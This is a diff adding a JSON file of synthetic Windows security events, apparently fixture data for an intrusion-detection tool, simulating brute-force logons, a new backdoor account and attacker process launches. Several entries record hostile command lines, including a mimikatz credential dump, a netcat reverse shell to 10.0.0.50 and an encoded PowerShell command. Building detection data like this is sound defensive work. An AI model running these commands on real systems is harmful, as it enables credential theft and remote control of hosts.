@@ -1,0 +1,174 @@
+[
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:19:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:20:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:21:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:22:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:23:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:24:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:25:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4625,
+    "TimeCreated": "2026-09-10T20:26:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "SYSTEM",
+    "TargetUserName": "administrator",
+    "IpAddress": "10.0.0.50",
+    "Status": "0xC000006D",
+    "LogonType": 3,
+    "Message": "An account failed to log on"
+  },
+  {
+    "EventID": 4624,
+    "TimeCreated": "2026-09-10T20:29:31.694054",
+    "Computer": "WS01.corp.local",
+    "SubjectUserName": "john.doe",
+    "TargetUserName": "john.doe",
+    "IpAddress": "192.168.1.100",
+    "LogonType": 2,
+    "Message": "An account was successfully logged on"
+  },
+  {
+    "EventID": 4624,
+    "TimeCreated": "2026-09-10T20:34:31.694054",
+    "Computer": "WS01.corp.local",
+    "SubjectUserName": "john.doe",
+    "TargetUserName": "john.doe",
+    "IpAddress": "192.168.1.100",
+    "LogonType": 2,
+    "Message": "An account was successfully logged on"
+  },
+  {
+    "EventID": 4624,
+    "TimeCreated": "2026-09-10T20:39:31.694054",
+    "Computer": "WS01.corp.local",
+    "SubjectUserName": "john.doe",
+    "TargetUserName": "john.doe",
+    "IpAddress": "192.168.1.100",
+    "LogonType": 2,
+    "Message": "An account was successfully logged on"
+  },
+  {
+    "EventID": 4688,
+    "TimeCreated": "2026-09-10T20:39:31.694054",
+    "Computer": "WS01.corp.local",
+    "SubjectUserName": "admin",
+    "NewProcessName": "C:\\Windows\\System32\\mimikatz.exe",
+    "CommandLine": "C:\\Tools\\mimikatz.exe privilege::debug sekurlsa::logonpasswords",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "Message": "A new process has been created: mimikatz.exe"
+  },
+  {
+    "EventID": 4688,
+    "TimeCreated": "2026-09-10T20:42:31.694054",
+    "Computer": "WS01.corp.local",
+    "SubjectUserName": "admin",
+    "NewProcessName": "C:\\Windows\\System32\\nc.exe",
+    "CommandLine": "nc.exe -e cmd.exe 10.0.0.50 4444",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "Message": "A new process has been created: nc.exe"
+  },
+  {
+    "EventID": 4688,
+    "TimeCreated": "2026-09-10T20:45:31.694054",
+    "Computer": "WS01.corp.local",
+    "SubjectUserName": "admin",
+    "NewProcessName": "C:\\Windows\\System32\\powershell.exe",
+    "CommandLine": "powershell.exe -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAKQ==",
+    "ParentProcessName": "C:\\Windows\\System32\\cmd.exe",
+    "Message": "A new process has been created: powershell.exe"
+  },
+  {
+    "EventID": 4672,
+    "TimeCreated": "2026-09-10T20:54:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "admin",
+    "Privileges": "SeDebugPrivilege SeBackupPrivilege SeRestorePrivilege SeTakeOwnershipPrivilege",
+    "Message": "Special privileges assigned to new logon"
+  },
+  {
+    "EventID": 4720,
+    "TimeCreated": "2026-09-10T20:59:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "admin",
+    "TargetUserName": "backdoor_user",
+    "Message": "A user account was created"
+  },
+  {
+    "EventID": 4726,
+    "TimeCreated": "2026-09-10T21:04:31.694054",
+    "Computer": "DC01.corp.local",
+    "SubjectUserName": "admin",
+    "TargetUserName": "temp_user",
+    "Message": "A user account was deleted"
+  }
+]
